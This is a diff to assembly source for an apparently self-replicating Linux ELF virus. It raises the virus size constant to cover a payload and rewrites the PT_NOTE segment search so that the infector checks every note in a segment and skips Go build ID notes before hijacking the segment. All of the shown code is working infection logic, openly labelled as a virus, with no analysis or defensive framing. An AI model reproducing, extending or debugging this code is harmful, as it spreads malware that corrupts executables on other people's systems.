@@ -113,7 +113,7 @@ VIRUS_STACK equ 5000              ; number of stack bytes for virus activities
 GETDENTS_COUNT equ 2048           ; number of bytes for storing directory entries
 VIRUS_IDENTIFIER equ 0x00434f52   ; 'ROC', used to mark infected executables
 GOBIN_IDENTIFIER equ 0x00006f47   ; Go\x00\x00, PT_NOTE name field for Go build ID note
-VIRUS_SIZE equ 931                ; size of virus code, used to check if this is gen 0
+VIRUS_SIZE equ 2562               ; virus_end - virus_start (includes payload; changes with art.asm)
 
 
 ;;; BEGIN DECRYPT STUB
@@ -303,11 +303,48 @@ file_loop:
 
 .search_phdrs:
     cmp dword [rax + r13 + P_TYPE], PT_NOTE
-    jz .patch_phdr
-    add r13w, [r11+E_PHENTSIZE]                           ; increment offset by phentsize
+    jnz .next_phdr
+
+    ;; found PT_NOTE — scan all notes in this segment for Go buildid.
+    ;; a single segment can pack multiple notes (e.g. GNU + Go),
+    ;; so we must check every note before converting.
+    push rcx                                           ; save phdr loop counter
+    mov rdx, [rax + r13 + P_OFFSET]                    ; file offset of note segment
+    add rdx, r11                                        ; rdx = addr of note data in mmap
+    xor ecx, ecx                                       ; ecx = offset within segment
+
+.scan_note:
+    lea rdi, [rcx + 16]                                ; need header (12) + 4 name bytes
+    cmp rdi, [rax + r13 + P_FILESZ]                    ; within segment bounds?
+    ja .note_scan_safe                                 ; exhausted segment, no Go note
+
+    cmp dword [rdx + rcx + 12], GOBIN_IDENTIFIER       ; note name == "Go\0\0"?
+    je .note_scan_skip                                 ; Go note found → skip segment
+
+    ;; advance: ecx += 12 + align4(namesz) + align4(descsz)
+    mov edi, [rdx + rcx]                               ; namesz
+    add edi, 3
+    and edi, 0xFFFFFFFC                                ; align to 4
+    mov esi, [rdx + rcx + 4]                           ; descsz
+    add esi, 3
+    and esi, 0xFFFFFFFC                                ; align to 4
+    add ecx, 12
+    add ecx, edi
+    add ecx, esi
+    jmp .scan_note
+
+.note_scan_safe:
+    pop rcx                                            ; restore loop counter
+    jmp .patch_phdr                                    ; safe to convert this segment
+
+.note_scan_skip:
+    pop rcx                                            ; restore loop counter
+
+.next_phdr:
+    add r13w, [r11+E_PHENTSIZE]                        ; increment offset by phentsize
     loop .search_phdrs
 
-    ;; exited loop without finding PT_NOTE, so just go to next file
+    ;; exited loop without finding suitable PT_NOTE, so just go to next file
     jmp .unmap_file
 
 .patch_phdr:
